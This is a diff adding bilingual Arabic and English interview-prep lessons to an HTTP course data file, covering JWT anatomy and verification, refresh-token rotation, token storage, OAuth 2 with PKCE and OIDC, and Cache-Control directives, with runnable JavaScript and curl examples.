+              "السيرفر يدي الـ client **token موقّع** (غالباً JWT) فيه الـ user id والصلاحيات وتاريخ الانتهاء. أي سيرفر يقدر يتحقق منه بالتوقيع من غير DB lookup.",
+              "- ✅ مناسب للـ APIs اللي بيستخدمها موبايل أو services تانية، وللـ microservices.",
+              "- ❌ صعب تعمل revoke قبل ما ينتهي (لازم denylist = رجعنا للـ state). ❌ لو اتسرق شغال لحد الـ exp. ❌ أكبر من الـ session id.",
+              "عشان كده الـ access token بيبقى **قصير العمر** (5–15 دقيقة) ومعاه refresh token."
+            ],
+            "en": [
+              "The server gives the client a **signed token** (usually a JWT) containing the user id, permissions and expiry. Any server can verify it by signature without a DB lookup.",
+              "- ✅ Good for APIs used by mobile apps or other services, and for microservices.",
+              "- ❌ Hard to revoke before expiry (you need a denylist = state again). ❌ A stolen token works until `exp`. ❌ Larger than a session id.",
+              "That is why access tokens are **short-lived** (5–15 minutes) and paired with a refresh token."
+            ]
+          },
+          "tip": {
+            "ar": "جملة للـ interview: \"للـ web app على نفس الـ domain بفضّل session cookie؛ للـ mobile والـ third-party APIs بستخدم short-lived access tokens + refresh tokens\".",
+            "en": "Interview line: \"For a same-site web app I prefer a session cookie; for mobile and third-party APIs I use short-lived access tokens plus refresh tokens\"."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Cookie ≠ session و token ≠ header",
+            "en": "Cookie ≠ session, token ≠ header"
+          },
+          "body": {
+            "ar": [
+              "متخلطش بين **الـ mechanism** و **الـ transport**: ممكن تحط JWT جوه cookie `HttpOnly`، وممكن تبعت session id في header. السؤالين منفصلين:",
+              "- **فين الـ state؟** على السيرفر (session) ولا جوه الـ token (stateless).",
+              "- **إزاي بيتنقل؟** cookie (تلقائي، محتاج CSRF protection) ولا `Authorization` header (يدوي من JS، معرض للـ XSS لو متخزن في JS)."
+            ],
+            "en": [
+              "Do not confuse the **mechanism** with the **transport**: you can put a JWT inside an `HttpOnly` cookie, or send a session id in a header. Two separate questions:",
+              "- **Where is the state?** On the server (session) or inside the token (stateless).",
+              "- **How is it carried?** A cookie (automatic, needs CSRF protection) or an `Authorization` header (set by JS, exposed to XSS if stored in JS)."
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Session = id عشوائي في cookie والـ state على السيرفر، revoke فوري",
+          "Token = موقّع وفيه الـ claims، مفيش lookup بس الـ revoke صعب",
+          "Access tokens قصيرة العمر + refresh token",
+          "افصل بين فين الـ state وإزاي بيتنقل"
+        ],
+        "en": [
+          "Session = random id in a cookie, state on the server, instant revocation",
+          "Token = signed with claims, no lookup, hard to revoke",
+          "Short-lived access tokens + a refresh token",
+          "Separate \"where is the state\" from \"how is it carried\""
+        ]
+      },
+      "related": [
+        "http-l22"
+      ]
+    },
+    {
+      "id": "http-c20",
+      "part": "auth",
+      "level": "advanced",
+      "title": {
+        "ar": "الـ JWT: التشريح والأخطاء الشائعة",
+        "en": "JWT: anatomy and pitfalls"
+      },
+      "intro": {
+        "ar": "الـ JWT في كل مكان، وأغلب الثغرات بتاعته جاية من سوء فهم إنه **موقّع مش مشفّر**.",
+        "en": "JWTs are everywhere, and most of their vulnerabilities come from misunderstanding that they are **signed, not encrypted**."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "3 أجزاء مفصولة بنقط",
+            "en": "Three dot-separated parts"
+          },
+          "body": {
+            "ar": [
+              "`header.payload.signature` — كل جزء **base64url** (زي base64 بس `-` و `_` ومن غير `=`).",
+              "- **Header**: `{\"alg\":\"HS256\",\"typ\":\"JWT\"}`.",
+              "- **Payload** (claims): `sub` (اليوزر)، `exp` (انتهاء)، `iat` (اتعمل إمتى)، `nbf` (مش صالح قبل)، `iss` (مين أصدره)، `aud` (لمين). كلها **بالثواني** مش milliseconds.",
+              "- **Signature**: HMAC (`HS256`، secret مشترك) أو توقيع RSA/ECDSA (`RS256`/`ES256`، private key يوقّع و public key يتحقق — مناسب لما services كتير بتتحقق).",
+              "**أي حد يقدر يقرا الـ payload** — متحطش فيه password أو بيانات حساسة."
+            ],
+            "en": [
+              "`header.payload.signature` — each part is **base64url** (base64 with `-` and `_` and no `=`).",
+              "- **Header**: `{\"alg\":\"HS256\",\"typ\":\"JWT\"}`.",
+              "- **Payload** (claims): `sub` (the user), `exp` (expiry), `iat` (issued at), `nbf` (not before), `iss` (issuer), `aud` (audience). All in **seconds**, not milliseconds.",
+              "- **Signature**: HMAC (`HS256`, shared secret) or an RSA/ECDSA signature (`RS256`/`ES256`, private key signs, public key verifies — good when many services verify).",
+              "**Anyone can read the payload** — never put passwords or sensitive data in it."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const b64url = s => btoa(s).replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');\nconst fromB64url = s => atob(s.replace(/-/g, '+').replace(/_/g, '/') + '='.repeat((4 - s.length % 4) % 4));\n\nconst header = { alg: 'HS256', typ: 'JWT' };\nconst payload = { sub: '42', role: 'admin', iat: 1767225600, exp: 1767226500 };\nconst token = b64url(JSON.stringify(header)) + '.' + b64url(JSON.stringify(payload)) + '.fake-signature';\n\nfunction decodeJwt(t) {\n  const [h, p] = t.split('.');\n  return { header: JSON.parse(fromB64url(h)), payload: JSON.parse(fromB64url(p)) };\n}\nconst { payload: claims } = decodeJwt(token);\nconsole.log(claims.role);                            // admin  (readable by anyone!)\nconsole.log(new Date(claims.exp * 1000).toISOString()); // 2026-01-01T00:15:00.000Z\n\nfunction checkTimes(c, nowSec, leeway = 30) {\n  if (c.nbf && nowSec + leeway < c.nbf) return 'not yet valid';\n  if (c.exp && nowSec - leeway >= c.exp) return 'expired';\n  return 'ok';\n}\nconsole.log(checkTimes(claims, 1767226000)); // ok\nconsole.log(checkTimes(claims, 1767226600)); // expired",
+            "try": {
+              "ar": "الصق JWT حقيقي من مشروعك في decodeJwt.",
+              "en": "Paste a real JWT from your project into decodeJwt."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "التحقق من التوقيع",
+            "en": "Verifying the signature"
+          },
+          "body": {
+            "ar": [
+              "الـ decode مش verify! في السيرفر لازم تعيد حساب التوقيع وتقارنه، **وبعدين** تشيك على `exp` و `nbf` و `iss` و `aud`.",
+              "استخدم library موثوقة (`jose` في Node، `firebase/php-jwt` أو Sanctum/Passport في Laravel) ومتكتبش crypto بإيدك في production."
+            ],
+            "en": [
+              "Decoding is not verifying! The server must recompute the signature and compare it, **then** check `exp`, `nbf`, `iss` and `aud`.",
+              "Use a trusted library (`jose` in Node, `firebase/php-jwt` or Sanctum/Passport in Laravel) — do not hand-roll crypto in production."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const enc = new TextEncoder();\nconst b64url = buf => btoa(String.fromCharCode(...new Uint8Array(buf))).replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');\nconst b64urlStr = s => b64url(enc.encode(s));\n\nasync function hmac(secret, data) {\n  const key = await crypto.subtle.importKey('raw', enc.encode(secret), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);\n  return b64url(await crypto.subtle.sign('HMAC', key, enc.encode(data)));\n}\nasync function signJwt(payload, secret) {\n  const data = b64urlStr(JSON.stringify({ alg: 'HS256', typ: 'JWT' })) + '.' + b64urlStr(JSON.stringify(payload));\n  return data + '.' + await hmac(secret, data);\n}\nasync function verifyJwt(token, secret) {\n  const [h, p, s] = token.split('.');\n  const header = JSON.parse(atob(h.replace(/-/g, '+').replace(/_/g, '/')));\n  if (header.alg !== 'HS256') return false;            // pin the algorithm!\n  return (await hmac(secret, h + '.' + p)) === s;\n}\nconst secret = 'a-long-random-server-secret';\nconst t = await signJwt({ sub: '42', role: 'user' }, secret);\nconsole.log(await verifyJwt(t, secret));              // true\n\nconst [h, , s] = t.split('.');\nconst forged = h + '.' + b64urlStr(JSON.stringify({ sub: '42', role: 'admin' })) + '.' + s;\nconsole.log(await verifyJwt(forged, secret));         // false",
+            "try": {
+              "ar": "جرّب verifyJwt بـ secret مختلف.",
+              "en": "Call verifyJwt with a different secret."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الأخطاء الشائعة",
+            "en": "Common pitfalls"
+          },
+          "body": {
+            "ar": [
+              "- **`alg: none`** أو **algorithm confusion** (توقيع HS256 بالـ public key بتاع RS256): ثبّت الـ algorithm المسموح في الـ verify ومتاخدهوش من الـ header.",
+              "- secret ضعيف لـ HS256 → يتكسر offline بـ brute force. استخدم 256 bit عشوائي على الأقل.",
+              "- `exp` طويل جداً (أيام) ومفيش revoke.",
+              "- متشيكش على `aud` و `iss` → token معمول لـ service تانية يتقبل عندك.",
+              "- تخزين الـ JWT في `localStorage` → أي XSS يسرقه (الشابتر الجاي).",
+              "- استخدام JWT كـ session طويلة بدل session عادية من غير سبب."
+            ],
+            "en": [
+              "- **`alg: none`** or **algorithm confusion** (an HS256 signature made with the RS256 public key): pin the allowed algorithm in verify; never trust the header’s.",
+              "- A weak HS256 secret → cracked offline by brute force. Use at least 256 random bits.",
+              "- A very long `exp` (days) with no revocation.",
+              "- Not checking `aud` and `iss` → a token minted for another service is accepted by yours.",
+              "- Storing JWTs in `localStorage` → any XSS steals them (next chapter).",
+              "- Using JWTs as long-lived sessions without a reason to."
+            ]
+          },
+          "tip": {
+            "ar": "\"JWT موقّع مش مشفّر؛ الـ decode مش verify؛ وثبّت الـ alg\" — تلات جمل بتكسب بيهم النقطة.",
+            "en": "\"A JWT is signed, not encrypted; decode is not verify; pin the alg\" — three lines that win the point."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "JWT = header.payload.signature بـ base64url",
+          "الـ payload مقروء لأي حد — موقّع مش مشفّر",
+          "exp / nbf / iat بالثواني، وشيك على iss و aud",
+          "Verify بـ algorithm ثابت؛ احذر alg none و algorithm confusion"
+        ],
+        "en": [
+          "JWT = header.payload.signature in base64url",
+          "The payload is readable by anyone — signed, not encrypted",
+          "exp / nbf / iat are in seconds; also check iss and aud",
+          "Verify with a pinned algorithm; beware alg none and algorithm confusion"
+        ]
+      },
+      "related": [
+        "http-l22",
+        "http-l23"
+      ]
+    },
+    {
+      "id": "http-c21",
+      "part": "auth",
+      "level": "advanced",
+      "title": {
+        "ar": "الـ Refresh tokens وتخزين الـ tokens",
+        "en": "Refresh tokens and storing tokens"
+      },
+      "intro": {
+        "ar": "الـ access token القصير أأمن بس مزعج لو اليوزر يعمل login كل 15 دقيقة. الحل refresh tokens — وفين تخزنهم هو نص الأمان.",
+        "en": "Short-lived access tokens are safer but annoying if users log in every 15 minutes. Refresh tokens fix that — and where you store them is half of the security."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "Access + refresh",
+            "en": "Access + refresh"
+          },
+          "body": {
+            "ar": [
+              "- **Access token**: قصير (5–15 دقيقة)، بيتبعت مع كل API request.",
+              "- **Refresh token**: طويل (أيام/أسابيع)، **بيتبعت لـ endpoint واحد بس** (`POST /auth/refresh`) عشان يجيب access token جديد. وده بيكون **stateful** (متخزن في الـ DB) عشان تقدر تعمله revoke.",
+              "- **Rotation**: كل refresh بيرجع refresh token **جديد** والقديم يتلغى. لو حد استخدم token قديم تاني = سرقة → الغي العيلة كلها (**reuse detection**)."
+            ],
+            "en": [
+              "- **Access token**: short (5–15 minutes), sent with every API request.",
+              "- **Refresh token**: long (days/weeks), **sent to one endpoint only** (`POST /auth/refresh`) to get a new access token. It is **stateful** (stored in the DB) so it can be revoked.",
+              "- **Rotation**: each refresh returns a **new** refresh token and invalidates the old one. If an old token is used again = theft → revoke the whole family (**reuse detection**)."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: refresh token rotation with reuse detection\nconst db = new Map();            // token -> { family, used }\nlet n = 0;\nconst issue = family => { const t = 'rt_' + (++n); db.set(t, { family, used: false }); return t; };\n\nfunction refresh(token) {\n  const rec = db.get(token);\n  if (!rec) return { status: 401 };\n  if (rec.used) {                                   // reuse = stolen\n    for (const [t, r] of db) if (r.family === rec.family) db.delete(t);\n    return { status: 401, reason: 'reuse detected, family revoked' };\n  }\n  rec.used = true;\n  return { status: 200, access: 'at_' + n, refresh: issue(rec.family) };\n}\nconst first = issue('fam1');\nconst r1 = refresh(first);\nconsole.log(r1);                 // { status: 200, access: 'at_1', refresh: 'rt_2' }\nconsole.log(refresh(first));     // { status: 401, reason: 'reuse detected, family revoked' }\nconsole.log(refresh(r1.refresh)); // { status: 401 }  (legit user must log in again)",
+            "try": {
+              "ar": "خلي المهاجم يستخدم rt_2 الأول بدل اليوزر وشوف النتيجة واحدة.",
+              "en": "Let the attacker use rt_2 first instead and see the same outcome."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "فين تخزن الـ tokens في الـ browser؟",
+            "en": "Where to store tokens in the browser?"
+          },
+          "body": {
+            "ar": [
+              "- **`localStorage` / `sessionStorage`**: سهل، بس أي JavaScript في الصفحة (XSS، أو package في الـ supply chain) يقرا الـ token ويبعته لبره. الأسوأ للـ refresh token.",
+              "- **Memory** (متغير في الـ JS): بيضيع مع الـ refresh بتاع الصفحة، ولسه XSS يقدر يستخدمه وانت فاتح، بس أصعب يتسرق للأبد.",
+              "- **Cookie `HttpOnly; Secure; SameSite`**: الـ JS مش شايفه أصلاً → أحسن حماية ضد سرقة الـ token. محتاج CSRF protection.",
+              "الشكل المنتشر: access token في الـ memory، و refresh token في cookie `HttpOnly` مقصورة على `Path=/auth/refresh`. أو الأبسط والأقوى: **BFF** (backend-for-frontend) — السيرفر بتاعك يمسك الـ tokens والـ browser ياخد session cookie بس."
+            ],
+            "en": [
+              "- **`localStorage` / `sessionStorage`**: easy, but any JavaScript on the page (XSS, or a supply-chain package) can read and exfiltrate the token. Worst for refresh tokens.",
+              "- **Memory** (a JS variable): lost on page reload; XSS can still use it while the page is open, but cannot steal it for good as easily.",
+              "- **`HttpOnly; Secure; SameSite` cookie**: invisible to JS → the best protection against token theft. Needs CSRF protection.",
+              "A popular pattern: access token in memory, refresh token in an `HttpOnly` cookie scoped to `Path=/auth/refresh`. Simpler and stronger: a **BFF** (backend-for-frontend) — your server holds the tokens and the browser only gets a session cookie."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "HTTP/1.1 200 OK\nContent-Type: application/json\nSet-Cookie: __Secure-rt=rt_8f2c...; HttpOnly; Secure; SameSite=Strict; Path=/auth/refresh; Max-Age=1209600\n\n{\"accessToken\":\"eyJhbGciOiJFUzI1NiJ9...\",\"expiresIn\":900}"
+          },
+          "tip": {
+            "ar": "XSS بيكسر أي طريقة تخزين بدرجة ما؛ الـ HttpOnly بيقلل الضرر بس مش بيغني عن الـ CSP والـ escaping.",
+            "en": "XSS defeats every storage option to some degree; HttpOnly limits the damage but does not replace CSP and escaping."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Logout و revoke",
+            "en": "Logout and revocation"
+          },
+          "body": {
+            "ar": [
+              "- امسح/الغي الـ refresh token في الـ DB وامسح الـ cookie (`Max-Age=0`).",
+              "- الـ access token هيفضل شغال لحد ما ينتهي — ده سبب إنه قصير. لو محتاج revoke فوري (اتغير الـ password، حساب اتقفل) استخدم denylist بالـ `jti` لحد الـ exp، أو `tokenVersion` في الـ user يتشيك عليه.",
+              "- \"Logout from all devices\" = الغي كل الـ refresh tokens بتاعة اليوزر."
+            ],
+            "en": [
+              "- Delete/revoke the refresh token in the DB and clear the cookie (`Max-Age=0`).",
+              "- The access token stays valid until it expires — that is why it is short. For instant revocation (password changed, account locked) use a `jti` denylist until `exp`, or a `tokenVersion` on the user that is checked.",
+              "- \"Log out of all devices\" = revoke all of the user’s refresh tokens."
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Access قصير + refresh طويل و stateful",
+          "Rotation + reuse detection بيكشف السرقة",
+          "localStorage = معرض للـ XSS؛ HttpOnly cookie أأمن",
+          "الـ BFF أبسط وأقوى نمط للـ SPAs",
+          "Revoke فوري محتاج denylist أو tokenVersion"
+        ],
+        "en": [
+          "Short access token + long, stateful refresh token",
+          "Rotation + reuse detection reveals theft",
+          "localStorage = exposed to XSS; an HttpOnly cookie is safer",
+          "A BFF is the simplest, strongest pattern for SPAs",
+          "Instant revocation needs a denylist or tokenVersion"
+        ]
+      },
+      "related": [
+        "http-l23"
+      ]
+    },
+    {
+      "id": "http-c22",
+      "part": "auth",
+      "level": "advanced",
+      "title": {
+        "ar": "OAuth 2 و PKCE و OpenID Connect",
+        "en": "OAuth 2, PKCE and OpenID Connect"
+      },
+      "intro": {
+        "ar": "\"Login with Google\" وراه OAuth 2 + OIDC. السؤال المعتاد: اشرح الـ flow، وليه PKCE، وإيه الفرق بين OAuth و OIDC.",
+        "en": "\"Login with Google\" is OAuth 2 + OIDC under the hood. The usual questions: explain the flow, why PKCE, and the difference between OAuth and OIDC."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "OAuth 2 = authorization، مش authentication",
+            "en": "OAuth 2 = authorization, not authentication"
+          },
+          "body": {
+            "ar": [
+              "OAuth 2 بيخلي app (الـ **client**) ياخد صلاحية محدودة (**scopes**) على بيانات يوزر (**resource owner**) عند service تانية (**resource server**)، من غير ما ياخد الـ password. اللي بيدي الـ tokens هو الـ **authorization server**.",
+              "الأدوار: اليوزر، الـ client (تطبيقك)، الـ authorization server (Google)، الـ resource server (Google Calendar API).",
+              "**OpenID Connect (OIDC)** طبقة فوق OAuth 2 للـ **authentication**: بتضيف `id_token` (JWT فيه مين اليوزر: `sub`، `email`، `aud`، `nonce`) و scope `openid` و endpoint `userinfo`."
+            ],
+            "en": [
+              "OAuth 2 lets an app (the **client**) get limited access (**scopes**) to a user’s (**resource owner**) data on another service (**resource server**) without getting the password. The **authorization server** issues the tokens.",
+              "Roles: the user, the client (your app), the authorization server (Google), the resource server (Google Calendar API).",
+              "**OpenID Connect (OIDC)** is a layer on top of OAuth 2 for **authentication**: it adds an `id_token` (a JWT saying who the user is: `sub`, `email`, `aud`, `nonce`), the `openid` scope and a `userinfo` endpoint."
+            ]
+          },
+          "tip": {
+            "ar": "الـ access token للـ API، والـ id_token لتطبيقك عشان يعرف مين اللي دخل — متبعتش الـ id_token للـ APIs.",
+            "en": "The access token is for the API; the id_token is for your app to know who logged in — do not send id_tokens to APIs."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Authorization Code + PKCE",
+            "en": "Authorization Code + PKCE"
+          },
+          "body": {
+            "ar": [
+              "ده الـ flow الموصى بيه لكل حاجة النهارده (OAuth 2.1): SPAs، موبايل، وسيرفرات. الـ implicit flow و password grant اتلغوا.",
+              "- الـ client يولّد `code_verifier` عشوائي، ويحسب `code_challenge = BASE64URL(SHA256(verifier))`.",
+              "- يحوّل اليوزر لـ `/authorize?response_type=code&client_id=...&redirect_uri=...&scope=openid email&state=...&code_challenge=...&code_challenge_method=S256`.",
+              "- اليوزر يعمل login ويوافق → redirect لـ `redirect_uri?code=...&state=...`. الـ client يتأكد إن `state` هو نفسه (ضد CSRF).",
+              "- الـ client يبعت `POST /token` بالـ `code` + الـ `code_verifier`. السيرفر يحسب الـ hash ويقارنه بالـ challenge → يرجّع tokens.",
+              "الفكرة: لو حد سرق الـ `code` من الـ redirect، ميقدرش يستخدمه من غير الـ verifier اللي عمره ما اتبعت في الـ URL."
+            ],
+            "en": [
+              "This is the recommended flow for everything today (OAuth 2.1): SPAs, mobile and servers. The implicit flow and password grant are deprecated.",
+              "- The client generates a random `code_verifier` and computes `code_challenge = BASE64URL(SHA256(verifier))`.",
+              "- It redirects the user to `/authorize?response_type=code&client_id=...&redirect_uri=...&scope=openid email&state=...&code_challenge=...&code_challenge_method=S256`.",
+              "- The user logs in and consents → redirect to `redirect_uri?code=...&state=...`. The client checks `state` matches (against CSRF).",
+              "- The client sends `POST /token` with the `code` + `code_verifier`. The server hashes it and compares with the challenge → returns tokens.",
+              "The point: anyone who steals the `code` from the redirect cannot use it without the verifier, which never travelled in a URL."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const b64url = buf => btoa(String.fromCharCode(...new Uint8Array(buf)))\n  .replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');\n\nasync function challengeFor(verifier) {\n  return b64url(await crypto.subtle.digest('SHA-256', new TextEncoder().encode(verifier)));\n}\n// The example from RFC 7636\nconst verifier = 'dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk';\nconsole.log(await challengeFor(verifier)); // E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM\n\nconst authorize = new URL('https://accounts.example.com/authorize');\nauthorize.search = new URLSearchParams({\n  response_type: 'code', client_id: 'shop-web', redirect_uri: 'https://shop.example.com/callback',\n  scope: 'openid email', state: 'xyz789', code_challenge: await challengeFor(verifier), code_challenge_method: 'S256',\n});\nconsole.log(authorize.searchParams.get('scope'));        // openid email\nconsole.log(authorize.href.includes('scope=openid+email')); // true\n\n// A fresh verifier for real use\nconst fresh = b64url(crypto.getRandomValues(new Uint8Array(32)));\nconsole.log(fresh.length); // 43",
+            "try": {
+              "ar": "غيّر حرف في الـ verifier وشوف الـ challenge اتغير كله.",
+              "en": "Change one character of the verifier and watch the whole challenge change."
+            }
+          },
+          "tip": {
+            "ar": "الـ `redirect_uri` لازم يتطابق بالظبط مع المسجّل — من غير wildcards.",
+            "en": "The `redirect_uri` must match the registered one exactly — no wildcards."
+          }
+        },
+        {
+          "heading": {
+            "ar": "Client credentials ونصايح",
+            "en": "Client credentials and tips"
+          },
+          "body": {
+            "ar": [
+              "- **Client credentials** grant: service-to-service من غير يوزر (cron job بيكلم API).",
+              "- **Confidential client** (سيرفر عنده secret) مقابل **public client** (SPA/موبايل مينفعش يخبّي secret → PKCE إجباري).",
+              "- تحقق من الـ `id_token`: التوقيع (بالـ JWKS)، `iss`، `aud` = الـ client_id بتاعك، `exp`، و `nonce`.",
+              "- اطلب أقل scopes ممكنة."
+            ],
+            "en": [
+              "- **Client credentials** grant: service-to-service with no user (a cron job calling an API).",
+              "- **Confidential client** (a server holding a secret) vs **public client** (SPA/mobile cannot hide a secret → PKCE is mandatory).",
+              "- Validate the `id_token`: signature (via JWKS), `iss`, `aud` = your client_id, `exp` and `nonce`.",
+              "- Request the fewest scopes possible."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "# Exchange the code for tokens (server or SPA)\ncurl -X POST https://accounts.example.com/token \\\n  -d grant_type=authorization_code \\\n  -d code=SplxlOBeZQQYbYS6WxSbIA \\\n  -d redirect_uri=https://shop.example.com/callback \\\n  -d client_id=shop-web \\\n  -d code_verifier=dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk\n\n# Service-to-service\ncurl -X POST https://accounts.example.com/token \\\n  -u reports-job:CLIENT_SECRET \\\n  -d grant_type=client_credentials -d scope=reports.read"
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "OAuth 2 = authorization (scopes)، OIDC = authentication (id_token)",
+          "Authorization Code + PKCE هو الـ flow لكل حاجة النهارده",
+          "state ضد الـ CSRF، و code_verifier بيحمي الـ code",
+          "Implicit و password grant اتلغوا",
+          "Client credentials للـ service-to-service"
+        ],
+        "en": [
+          "OAuth 2 = authorization (scopes); OIDC = authentication (id_token)",
+          "Authorization Code + PKCE is the flow for everything today",
+          "state protects against CSRF; code_verifier protects the code",
+          "Implicit and password grants are deprecated",
+          "Client credentials for service-to-service"
+        ]
+      },
+      "related": [
+        "http-l24"
+      ]
+    },
+    {
+      "id": "http-c23",
+      "part": "perf",
+      "level": "intermediate",
+      "title": {
+        "ar": "الـ HTTP caching و Cache-Control",
+        "en": "HTTP caching and Cache-Control"
+      },
+      "intro": {
+        "ar": "أسرع request هو اللي مبيتبعتش أصلاً. الـ `Cache-Control` بيقرر مين يخزن الـ response وقد إيه.",
+        "en": "The fastest request is the one never sent. `Cache-Control` decides who may store a response and for how long."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "أنواع الـ caches",
+            "en": "Kinds of caches"
+          },
+          "body": {
+            "ar": [
+              "- **Private cache**: الـ browser cache بتاع اليوزر لوحده.",
+              "- **Shared cache**: CDN أو reverse proxy (Varnish، Nginx) بيخدم يوزرز كتير — **أوعى** يتخزن فيه حاجة شخصية.",
+              "الـ response بيبقى **fresh** طول ما عمره أقل من الـ freshness lifetime، فيتخدم من الـ cache من غير ما نكلم السيرفر. لما يبقى **stale** لازم **revalidation** (الشابتر الجاي)."
+            ],
+            "en": [
+              "- **Private cache**: the user’s own browser cache.",
+              "- **Shared cache**: a CDN or reverse proxy (Varnish, Nginx) serving many users — **never** store personal data there.",
+              "A response is **fresh** while its age is below its freshness lifetime and is served from cache without contacting the server. Once **stale** it needs **revalidation** (next chapter)."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "أهم الـ directives",
+            "en": "The key directives"
+          },
+          "body": {
+            "ar": [
+              "- `max-age=N`: fresh لمدة N ثانية.",
+              "- `s-maxage=N`: زي max-age بس للـ **shared caches** بس (وبتغلب عليها هناك).",
+              "- `public` / `private`: مسموح للـ shared cache يخزن ولا للـ browser بس. أي response فيه `Authorization` مبيتخزنش في shared cache إلا لو قلت `public` أو `s-maxage`.",
+              "- `no-cache`: **خزّن عادي** بس اعمل revalidate مع السيرفر قبل كل استخدام. (الاسم مضلل!)",
+              "- `no-store`: متخزنش خالص — للبيانات الحساسة (صفحة الحساب البنكي).",
+              "- `immutable`: الملف ده مش هيتغير أبداً، متعملش revalidate حتى لو اليوزر عمل reload.",
+              "- `stale-while-revalidate=N`: رجّع النسخة القديمة فوراً وحدّث في الـ background."
+            ],
+            "en": [
+              "- `max-age=N`: fresh for N seconds.",
+              "- `s-maxage=N`: like max-age but only for **shared caches** (and overrides it there).",
+              "- `public` / `private`: whether shared caches may store it or only the browser. A response to a request with `Authorization` is not stored by shared caches unless `public` or `s-maxage` is set.",
+              "- `no-cache`: **do store it**, but revalidate with the server before every use. (Misleading name!)",
+              "- `no-store`: never store it — for sensitive data (a bank account page).",
+              "- `immutable`: this file will never change; do not revalidate even on reload.",
+              "- `stale-while-revalidate=N`: serve the stale copy instantly and refresh in the background."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function parseCacheControl(value = '') {\n  const out = {};\n  for (const part of value.split(',')) {\n    const [k, v] = part.trim().split('=');\n    if (k) out[k.toLowerCase()] = v === undefined ? true : Number(v.replace(/\"/g, ''));\n  }\n  return out;\n}\nfunction isFresh(headers, { shared = false, now }) {\n  const cc = parseCacheControl(headers['cache-control']);\n  if (cc['no-store'] || cc['no-cache']) return false;\n  if (shared && cc.private) return false;\n  const lifetime = shared && cc['s-maxage'] !== undefined ? cc['s-maxage'] : cc['max-age'];\n  if (lifetime === undefined) return false;\n  const age = Number(headers.age || 0) + Math.max(0, (now - headers.storedAt) / 1000);\n  return age < lifetime;\n}\nconst res = { 'cache-control': 'public, max-age=60, s-maxage=600', age: '30', storedAt: 0 };\nconsole.log(isFresh(res, { now: 20000 }));               // true   (30 + 20 < 60)\nconsole.log(isFresh(res, { now: 40000 }));               // false  (70 >= 60)\nconsole.log(isFresh(res, { now: 40000, shared: true })); // true   (70 < 600)\nconsole.log(isFresh({ 'cache-control': 'private, max-age=60', storedAt: 0 }, { now: 0, shared: true })); // false",
+            "try": {
+              "ar": "جرّب \"no-cache, max-age=60\" وفكّر ليه النتيجة false.",
+              "en": "Try \"no-cache, max-age=60\" and think about why it is false."
+            }
+          },
+          "tip": {
+            "ar": "الـ `Age` header بيقول الـ response قعد قد إيه في caches قبل كده — لازم يتحسب في العمر.",
+            "en": "The `Age` header says how long the response already sat in upstream caches — it counts toward its age."
+          }
+        },
+        {
+          "heading": {
+            "ar": "استراتيجية عملية",
+            "en": "A practical strategy"
+          },
+          "body": {
+            "ar": [
+              "- **Static assets بـ hash في الاسم** (`app.3f9a2c.js` من Vite/Next): `Cache-Control: public, max-age=31536000, immutable`. أي تغيير = اسم جديد.",
+              "- **الـ HTML**: `no-cache` (أو `max-age=0, must-revalidate`) عشان اليوزر ياخد آخر deploy، ومعاه ETag.",
+              "- **API عامة** (list منتجات): `public, s-maxage=60, stale-while-revalidate=300` على الـ CDN.",
+              "- **API شخصية** (`/me`): `private, no-cache` أو `no-store` لو حساسة."
+            ],
+            "en": [
+              "- **Hashed static assets** (`app.3f9a2c.js` from Vite/Next): `Cache-Control: public, max-age=31536000, immutable`. Any change = a new name.",
+              "- **HTML**: `no-cache` (or `max-age=0, must-revalidate`) so users get the latest deploy, with an ETag.",
+              "- **Public API** (product list): `public, s-maxage=60, stale-while-revalidate=300` on the CDN.",
+              "- **Personal API** (`/me`): `private, no-cache`, or `no-store` if sensitive."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "# Hashed bundle\nGET /assets/app.3f9a2c.js  -> Cache-Control: public, max-age=31536000, immutable\n# HTML shell\nGET /                      -> Cache-Control: no-cache   + ETag: \"html-v42\"\n# Public product list on the CDN\nGET /api/products          -> Cache-Control: public, max-age=0, s-maxage=60, stale-while-revalidate=300\n# Account page\nGET /api/me                -> Cache-Control: private, no-store"
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Private = الـ browser، shared = CDN/proxy",
+          "max-age للكل، s-maxage للـ shared بس",
+          "no-cache = خزّن بس اعمل revalidate؛ no-store = متخزنش",
+          "Hashed assets: max-age سنة + immutable؛ HTML: no-cache + ETag",
+          "العمر = Age + الوقت من ساعة التخزين"
+        ],
+        "en": [
+          "Private = browser; shared = CDN/proxy",
+          "max-age for all, s-maxage for shared caches only",
+          "no-cache = store but revalidate; no-store = never store",
